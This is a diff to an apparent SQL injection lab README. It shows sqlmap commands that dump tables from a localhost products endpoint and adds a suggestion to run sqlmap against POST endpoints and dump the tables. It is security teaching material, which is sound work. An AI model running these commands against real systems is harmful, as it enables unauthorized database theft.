@@ -41,13 +41,15 @@ $ sqlmap -u "http://localhost:8080/products?sortBy=1" -D <db_name> -T <table_nam
 $ sqlmap -u "http://localhost:8080/products?sortBy=1" -D <db_name> -T <table_name> --dump
 ```
 
-## LAB idea
+## 💡 LAB idea
 
-Test the sqlmap script with POST endpoints.
+Test the sqlmap script with POST endpoints with
 
 ```bash
 $ sqlmap -u "URL" --data="POST_DATA" -p paramether_to_test <...>
 ```
+
+And try to obtain a dump from the tables.
 
 ## References
  1. [What is blind sqli?](https://brightsec.com/blog/blind-sql-injection/)
